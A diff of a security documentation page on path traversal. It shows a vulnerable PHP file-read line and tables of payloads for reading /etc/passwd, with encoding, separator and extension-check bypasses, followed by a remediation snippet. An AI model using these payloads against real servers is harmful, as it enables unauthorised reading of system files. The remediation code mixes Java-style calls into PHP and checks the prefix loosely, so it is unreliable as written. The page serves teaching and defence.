@@ -2,169 +2,65 @@
 
 --8<-- "components/legal-disclaimers.md:active"
 
-## Introduction
+## Core Concept
 
-Path traversal consists in manipulating the filepath of different assets to navigate through the webserver's filesystem remotely.
+Manipulate file paths to navigate the web server's filesystem remotely.
 
 ```html
+<!-- Intended request -->
 <img src="/images?path=dog.png"/>
-```
 
-If the back treats such requests like this :
+<!-- Vulnerable backend -->
+<?= file_get_contents("/var/www/images/" . $_GET["path"]); ?>
 
-```php
-<?= file_get_contents("/var/www/images" . $_GET["path"]); ?>
-```
-
-We can manipulate the filepath to go through the filesystem :
-
-```html
-<img src="/images?path=../../../etc/passwd"/>
-<!-- Createns /var/www/images/../../../etc/passwd, which is equivalent to /etc/passwd -->
-```
-
-!!! note "File path separator"
-	- `/` for unix/bsd/mac.
-	- `\` and `/` for Windows.
-
-!!! tip "Combine techniques"
-	All the techniques displayed here can be easily combined for more efficiency.
-## Traversal techniques
-
-### Absolute Path
-
->**Goal** : Go directly to the source.
-
-```html
-<img src="/images?path=dog.png"/>
-```
-
-- `/etc/passwd`
-
-```html
-<img src="/images?path=/etc/passwd"/>
-```
-
-### Relative path
-
-> **Goal** : Se baser sur le chemin relatif de la source d'images.
-
-```html
-<img src="/images?path=dog.png"/>
-```
-
-- `../../../etc/passwd`
-
-```html
+<!-- Injected (resolves to /etc/passwd) -->
 <img src="/images?path=../../../etc/passwd"/>
 ```
 
-### Initial file inclusion
+!!! note "Separators & Combinations"
+    - **Unix / BSD / macOS**: `/`
+    - **Windows**: `\` and `/`
+    - All techniques below can be combined to bypass filters.
 
-> **Goal** : Find and prepend the beginning of the usual path.
+---
 
-```html
-<img src="/images?path=dog.png"/>
-```
+## Traversal Techniques
 
-- `/var/www/images/../../../etc/passwd`
+| Technique | Goal | Payload Example |
+| :--- | :--- | :--- |
+| **Absolute path** | Jump directly to the target file | `/etc/passwd` |
+| **Relative path** | Climb up from the base directory | `../../../etc/passwd` |
+| **Base path inclusion** | Prepend the expected base directory | `/var/www/images/../../../etc/passwd` |
+| **Character doubling** | Bypass non-recursive `../` stripping (`..(../)/` → `../`) | `....//....//....//etc/passwd` |
+| **Separator escaping** | Escape the `/` character | `..\/..\/..\/etc\/passwd` |
+| **URL encoding (1x)** | Evade basic string filters | `%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd` |
+| **Double URL encoding (2x)** | Evade filters that decode once after checking | `%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd` |
 
-```html
-<img src="/images?path=/var/www/images/../../../etc/passwd"/>
-```
+### Extension Bypass
 
-### Doubling characters
+Falsify an extension check (e.g., requiring `.png`):
 
-> **Goal** : Evade symbol deletion of `..` from the string.
+| Technique | Payload Example |
+| :--- | :--- |
+| **Null byte (`\0`)** | `../../../etc/passwd%00.png` |
+| **GET parameter injection** | `../../../etc/passwd&format=png` |
+| **Fragment (`#`)** | `../../../etc/passwd#.png` |
 
-```html
-<img src="/images?path=dog.png"/>
-```
+---
 
-- `....//....//....//etc/passwd`
+## Remediation
 
-```html
-<img src="/images?path=....//....//....//etc/passwd"/>
-<!-- ..(../)/ : After deletion of pattern "../" (between brackets), it becomes ../
-```
-
-### Escaping the folder character
-
-> **Goal** : Escape the `/` character.
-
-```html
-<img src="/images?path=dog.png"/>
-```
-
-- `..\/..\/..\/etc\/passwd`
-
-```html
-<img src="/images?path=..\/..\/..\/etc\/passwd"/>
-```
-
-### Encoding
-
-> **Goal** : Encode the path once or twice to evade scanners.
-
-```html
-<img src="/images?path=dog.png"/>
-```
-
-- Encoded once : `%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd`
-
-```html
-<img src="/images?path=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd"/>
-```
-
-- Encoded twice : `%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd`
-
-```html
-<img src="/images?path=%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd"/>
-```
-
-### Manipulate file extension
-
-> **Goal** : Falsify extension check.
-
-```html
-<img src="/images?path=dog.png"/>
-```
-
-- With early string termination `\0` : `../../../etc/passwd%00.png`
-
-```html
-<img src="/images?path=../../../etc/passwd%00.png"/>
-```
-
-- By inserting yet another `GET` query : `../../../etc/passwd&format=png`
-
-```html
-<img src="/images?path=../../../etc/passwd&format=png"/>
-```
-
-- With `#` : `../../../etc/passwd#.png`
-
-```html
-<img src="/images?path=../../../etc/passwd#.png"/>
-```
-
-## How to resolve
-
-Use canonical paths to check that the resolved path corresponds to the allowed prefix.
+Resolve the **canonical path** and verify that it starts with the allowed base directory prefix.
 
 ```php
 <?php
-
-...
-
 $baseDir = "/var/www/images";
 $userInput = $_GET["filename"];
 
-// Resolves the user path.
+// Resolve user path to its canonical form
 $userPath = resolvePath($userInput);
 
-if ($userPath.getCanonicalPath().startsWith($baseDir))
-{
-	// Safe code
+if ($userPath->getCanonicalPath()->startsWith($baseDir)) {
+    // Safe code
 }
 ```
